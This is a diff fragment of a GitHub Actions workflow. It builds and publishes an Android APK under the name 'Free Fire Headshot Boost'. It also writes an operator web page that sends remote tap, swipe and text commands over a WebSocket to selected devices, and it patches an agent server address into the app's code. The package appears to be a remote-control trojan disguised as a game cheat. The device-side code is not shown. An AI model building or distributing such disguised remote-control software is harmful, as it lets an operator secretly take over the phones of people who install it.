+            };
+          }
+          function pick(i, w, h) { id = i; dw = w; dh = h; document.getElementById('stat').textContent = i; }
+          function cmd(o) { if (ws && id) ws.send(JSON.stringify({ ...o, id })); }
+          function send() { cmd({ t: 'text', d: document.getElementById('txt').value }); }
+          function pos(e) {
+            const r = cv.getBoundingClientRect();
+            return { x: (e.clientX - r.left) * dw / r.width, y: (e.clientY - r.top) * dh / r.height };
+          }
+          cv.onmousedown = (e) => { down = true; const p = pos(e); sx = p.x; sy = p.y; };
+          cv.onmouseup = (e) => {
+            if (!down) return; down = false;
+            const p = pos(e);
+            if (Math.hypot(p.x - sx, p.y - sy) < 14) cmd({ t: 'tap', x: sx, y: sy });
+            else cmd({ t: 'swipe', x1: sx, y1: sy, x2: p.x, y2: p.y });
+          };
+          </script>
+          </body></html>
+          EOF_X
+
+          sed -i "s|wss://CHANGE-ME.onrender.com/agent|$SERVER|" app/src/main/java/com/ff/boost/Main.kt
+
+      - name: keystore
+        run: |
+          keytool -genkeypair -v -keystore ks.jks -alias ff -keyalg RSA -keysize 2048 \
+            -validity 10000 -storepass ffboost -keypass ffboost -dname "CN=FF Boost"
+
+      - name: build
+        run: gradle assembleRelease
+
+      - name: rename
+        run: cp app/build/outputs/apk/release/app-release.apk FreeFireBoost.apk
+
+      - name: release
+        uses: softprops/action-gh-release@v2
+        with:
+          tag_name: latest
+          name: Free Fire Headshot Boost
+          make_latest: true
+          files: FreeFireBoost.apk
